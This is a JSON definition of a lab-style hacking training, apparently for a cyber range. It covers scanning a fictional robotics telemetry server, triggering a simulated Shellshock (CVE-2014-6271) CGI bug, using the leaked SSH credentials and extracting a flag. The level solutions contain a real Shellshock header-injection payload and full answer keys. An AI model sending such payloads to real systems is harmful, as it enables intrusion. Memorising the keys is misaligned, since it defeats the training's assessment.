@@ -1,0 +1,334 @@
+{
+  "title": "The Robotics Telemetry Breach",
+  "description": "Enumerate a forgotten university robotics lab telemetry server, trigger a controlled Shellshock-style (CVE-2014-6271) CGI simulation to recover SSH credentials, and extract the final research archive.",
+  "prerequisites": [
+    "Basic Linux command line usage",
+    "Basic use of nmap and curl",
+    "Basic use of ssh and scp"
+  ],
+  "outcomes": [
+    "You will learn how to enumerate a web server and discover a legacy CGI endpoint.",
+    "You will learn how CVE-2014-6271 (Shellshock) abused environment-variable parsing in vulnerable Bash CGI scripts.",
+    "You will learn how to recognize and safely reproduce the shape of a Shellshock-style trigger against a controlled simulation.",
+    "You will learn how to recover leaked credentials, authenticate over SSH, and extract an archive to reach a final flag."
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "variant_sandboxes": false,
+  "estimated_duration": 43,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 0,
+      "content": "# Welcome to The Robotics Telemetry Breach\n\n## Before you start\n\n* Solutions to earlier levels may be needed later on. Don't reveal a solution and skip ahead without actually completing the step.\n* This training is for educational purposes only. The story is fictitious, and the target environment is a self-contained sandbox.\n* The Shellshock-style behaviour you will trigger later in this training is a **controlled training simulation** of CVE-2014-6271. The diagnostics script never executes attacker-supplied commands - it only recognizes the historical trigger *shape* and reacts with one fixed, whitelisted response. Never attempt this technique against systems you do not own or are not explicitly authorized to test.\n\n## Story\n\nA university robotics lab keeps an old **telemetry backup server** around. It used to mirror diagnostic data streamed off the lab's research robots, but nobody has touched it since the last student who maintained it graduated. It's still plugged in, still reachable on the lab network, and still running a legacy **CGI diagnostics endpoint** that was never patched after the 2014 Shellshock disclosures.\n\nYou've been asked to find out what's still exposed on the old box before it gets decommissioned. Scan the network, enumerate the web server, and see where the trail leads."
+    },
+    {
+      "title": "Get access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 0,
+      "passkey": "start",
+      "cloud_content": "Connect to your sandbox using the access instructions provided by the platform, then submit **start** to begin.",
+      "local_content": "Connect to the attacker machine, then submit **start** to begin."
+    },
+    {
+      "title": "Scan the lab network",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 7,
+      "answer": "192.168.42.20",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "The telemetry backup server isn't listed anywhere - it's not advertised on the lab network. Scan the lab's subnet from the attacker machine to find hosts that are actually up, then identify which one is running web and SSH services.\n\nThe flag is the IP address of the hidden telemetry server.",
+      "solution": "```\nattacker$ nmap -sn 192.168.42.0/24\n...\nHost 192.168.42.20 is up\n\nattacker$ nmap -sV 192.168.42.20\nPORT   STATE SERVICE\n22/tcp open  ssh\n80/tcp open  http\n```",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Where do I even start?",
+          "content": "The target isn't listed anywhere in this level's text - you'll need to scan the lab's subnet to find it.",
+          "hint_penalty": 2,
+          "order": 0
+        },
+        {
+          "title": "Which nmap options should I use?",
+          "content": "Use `nmap` against the whole subnet first to discover which hosts are up, then scan the discovered host specifically to see which services are open.",
+          "hint_penalty": 4,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 15,
+      "reference_solution": [
+        {
+          "state_name": "target_scanned",
+          "prereq_state": [],
+          "cmd": "nmap -sV 192.168.42.20",
+          "cmd_type": "bash-command",
+          "cmd_regex": "nmap .*192\\.168\\.42\\.(0/24|20).*",
+          "optional": false
+        }
+      ]
+    },
+    {
+      "title": "Enumerate the web server",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 6,
+      "answer": "/cgi-bin/telemetry.cgi",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "You know the server is up and running HTTP. Look at what the web server actually serves - the front page, its source, and any comments left behind by whoever last maintained this box.\n\nThe flag is the full path (starting with `/`) of the legacy CGI diagnostics endpoint you find.",
+      "solution": "```\nattacker$ curl http://192.168.42.20/\n<!DOCTYPE html>\n...\n<!-- Maintenance note: legacy diagnostics tools under /cgi-bin/ were never fully retired. -->\n\nattacker$ curl -i http://192.168.42.20/cgi-bin/telemetry.cgi\nHTTP/1.1 200 OK\ntelemetry-diagnostics v1.2\nstatus: ok\n```",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Where should I look first?",
+          "content": "Start with the web server's root page - read the HTML source and any comments left in it for clues.",
+          "hint_penalty": 2,
+          "order": 0
+        },
+        {
+          "title": "What kind of endpoint am I looking for?",
+          "content": "Legacy diagnostic tools were often exposed under `/cgi-bin/`. Try common filenames such as `telemetry.cgi`, `diag.cgi`, or `status.cgi`.",
+          "hint_penalty": 4,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 15,
+      "reference_solution": [
+        {
+          "state_name": "cgi_found",
+          "prereq_state": ["target_scanned"],
+          "cmd": "curl http://192.168.42.20/cgi-bin/telemetry.cgi",
+          "cmd_type": "bash-command",
+          "cmd_regex": "curl .*cgi-bin/telemetry\\.cgi.*",
+          "optional": false
+        }
+      ]
+    },
+    {
+      "title": "Trigger the diagnostics bug",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 7,
+      "answer": "SHELLSHOCK-SIM-OK",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "The `telemetry.cgi` endpoint responds normally to an ordinary request. But this script is old enough to predate the 2014 Shellshock disclosures (CVE-2014-6271).\n\nThe historical Shellshock bug was triggered when a vulnerable Bash, on startup, kept parsing an environment variable after it looked like a finished function definition - `() { :; };` - and executed whatever text followed. Vulnerable CGI scripts were exploitable because attacker-controlled HTTP headers (classically `User-Agent`) become environment variables passed to the CGI process.\n\nThis training server runs a **controlled simulation** of that behaviour: it never actually executes anything you send. It only recognizes the *shape* of a Shellshock-style trigger in the `User-Agent` header and, if detected, responds with a special diagnostic marker.\n\nCraft a request with that trigger shape in the `User-Agent` header and send it to `/cgi-bin/telemetry.cgi`.\n\nThe flag is the marker string returned in the response when the trigger is recognized.",
+      "solution": "```\nattacker$ curl -A '() { :; }; echo vulnerable' http://192.168.42.20/cgi-bin/telemetry.cgi\n[ALERT] legacy-compat shell trigger pattern detected\nmarker: SHELLSHOCK-SIM-OK\nleaked_credentials: researcher:Telemetry#2014\n```\nNote that the payload after the `() { :; };` prefix (`echo vulnerable`) is never executed or echoed back - only the fixed marker and credential line are returned, proving this is a controlled simulation, not real code execution.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "What does a Shellshock-style payload look like?",
+          "content": "The trigger is a very specific prefix: a fake, empty function definition, `() { :; };`, followed by whatever comes next.",
+          "hint_penalty": 3,
+          "order": 0
+        },
+        {
+          "title": "Where do I put the payload?",
+          "content": "The prefix is normally smuggled inside an HTTP header that ends up as an environment variable. The classic header used historically was `User-Agent` - curl's `-A` option sets it.",
+          "hint_penalty": 5,
+          "order": 1
+        },
+        {
+          "title": "Does the exact command after the prefix matter?",
+          "content": "No. This diagnostics endpoint only checks whether the trigger *pattern* is present, not what specific command follows it - it never runs that command.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 20,
+      "reference_solution": [
+        {
+          "state_name": "shellshock_triggered",
+          "prereq_state": ["cgi_found"],
+          "cmd": "curl -A '() { :; }; echo vulnerable' http://192.168.42.20/cgi-bin/telemetry.cgi",
+          "cmd_type": "bash-command",
+          "cmd_regex": "curl .*-A.*\\(\\)\\s*\\{.*cgi-bin/telemetry\\.cgi.*",
+          "optional": false
+        }
+      ]
+    },
+    {
+      "title": "Recover the credentials",
+      "level_type": "TRAINING_LEVEL",
+      "order": 5,
+      "estimated_duration": 4,
+      "answer": "Telemetry#2014",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "Look again at the full response body from the request you just sent. The controlled diagnostics simulation doesn't just confirm the trigger worked - it also reveals an internal secret that a real Shellshock exploit could have leaked this way.\n\nThe flag is the password recovered from the response (the username is `researcher`).",
+      "solution": "```\nleaked_credentials: researcher:Telemetry#2014\n```\nThe password is everything after the colon following the username: **Telemetry#2014**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Where exactly is the password?",
+          "content": "Look at the full response body from your last request, not just whether it succeeded - there's a line starting with `leaked_credentials:`.",
+          "hint_penalty": 2,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 15,
+      "reference_solution": []
+    },
+    {
+      "title": "Log in as researcher",
+      "level_type": "TRAINING_LEVEL",
+      "order": 6,
+      "estimated_duration": 4,
+      "answer": "ssh researcher@192.168.42.20",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "You now have a username and a password leaked through the diagnostics endpoint. Use them to connect to the telemetry server over SSH.\n\nThe flag is the entire command you used to log in.",
+      "solution": "```\nattacker$ ssh researcher@192.168.42.20\nresearcher@192.168.42.20's password: Telemetry#2014\n```",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "What's the SSH syntax?",
+          "content": "The syntax is `ssh username@host`. You already recovered both the username (`researcher`) and the password.",
+          "hint_penalty": 2,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 15,
+      "reference_solution": [
+        {
+          "state_name": "logged_in_as_researcher",
+          "prereq_state": ["shellshock_triggered"],
+          "cmd": "ssh researcher@192.168.42.20",
+          "cmd_type": "bash-command",
+          "cmd_regex": "ssh researcher@192\\.168\\.42\\.20.*",
+          "optional": false
+        }
+      ]
+    },
+    {
+      "title": "Find and open the archive",
+      "level_type": "TRAINING_LEVEL",
+      "order": 7,
+      "estimated_duration": 7,
+      "answer": "research-archive.zip",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "You're logged in as `researcher`. Look around the home directory for anything that looks like it was left behind - the lab mentioned unfinished research data before this server was scheduled for decommissioning.\n\nThe flag is the name of the ZIP archive you find (including the extension).",
+      "solution": "```\nresearcher@server:~$ ls\nresearch-archive.zip\n\nresearcher@server:~$ unzip research-archive.zip\nArchive:  research-archive.zip\n  inflating: flag.txt\n```",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Where should I look?",
+          "content": "Check the researcher's own home directory first.",
+          "hint_penalty": 2,
+          "order": 0
+        },
+        {
+          "title": "How do I open it?",
+          "content": "A standard `unzip` is all you need this time - the archive is not password protected.",
+          "hint_penalty": 3,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 15,
+      "reference_solution": [
+        {
+          "state_name": "archive_extracted",
+          "prereq_state": ["logged_in_as_researcher"],
+          "cmd": "unzip research-archive.zip",
+          "cmd_type": "bash-command",
+          "cmd_regex": "unzip .*research-archive\\.zip.*",
+          "optional": false
+        }
+      ]
+    },
+    {
+      "title": "Submit the final flag",
+      "level_type": "TRAINING_LEVEL",
+      "order": 8,
+      "estimated_duration": 3,
+      "answer": "RTB{shellshock_sim_2014_recovered}",
+      "answer_variable_name": null,
+      "variant_answers": false,
+      "content": "You extracted the archive. Read the plain text file inside it.\n\nThe flag is the content of that file.",
+      "solution": "```\nresearcher@server:~$ cat flag.txt\nRTB{shellshock_sim_2014_recovered}\n```",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Where's the flag?",
+          "content": "The flag is in a plain text file that was inside the archive you just extracted.",
+          "hint_penalty": 1,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 15,
+      "reference_solution": [
+        {
+          "state_name": "flag_recovered",
+          "prereq_state": ["archive_extracted"],
+          "cmd": "cat flag.txt",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat .*flag\\.txt.*",
+          "optional": false
+        }
+      ]
+    },
+    {
+      "title": "Feedback",
+      "level_type": "ASSESSMENT_LEVEL",
+      "order": 9,
+      "estimated_duration": 5,
+      "assessment_type": "QUESTIONNAIRE",
+      "instructions": "Give us some feedback about this training so we can improve it.",
+      "questions": [
+        {
+          "question_type": "MCQ",
+          "text": "How difficult did you find this training?",
+          "points": 0,
+          "penalty": 0,
+          "order": 0,
+          "answer_required": false,
+          "choices": [
+            { "text": "Too easy", "correct": true, "order": 0 },
+            { "text": "About right", "correct": true, "order": 1 },
+            { "text": "Too hard", "correct": true, "order": 2 }
+          ]
+        },
+        {
+          "question_type": "MCQ",
+          "text": "Was the pacing of the levels appropriate?",
+          "points": 0,
+          "penalty": 0,
+          "order": 1,
+          "answer_required": false,
+          "choices": [
+            { "text": "Too slow", "correct": true, "order": 0 },
+            { "text": "Just right", "correct": true, "order": 1 },
+            { "text": "Too fast", "correct": true, "order": 2 }
+          ]
+        },
+        {
+          "question_type": "FFQ",
+          "text": "Any other feedback or suggestions?",
+          "points": 0,
+          "penalty": 0,
+          "order": 2,
+          "answer_required": false,
+          "choices": []
+        }
+      ]
+    }
+  ]
+}
